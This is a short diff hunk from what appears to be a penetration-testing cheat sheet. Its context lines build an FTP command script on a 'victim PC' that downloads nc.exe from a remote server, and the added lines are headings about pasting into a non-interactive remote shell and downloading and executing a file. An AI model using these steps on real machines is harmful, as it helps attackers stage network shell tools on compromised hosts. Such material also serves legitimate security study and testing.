@@ -30,3 +30,7 @@ In victim PC, use "echo" to create a file with FTP commands. Replace ftpuser/ftp
 * echo GET nc.exe >> ftp.txt
 * echo bye >> ftp.txt
 * ftp -v -n -s:ftp.txt
+
+## Copy and paste to non-interactive remote shell
+* To copy content of the above file in a non-interactive remote shell 
+* To execute and download a file
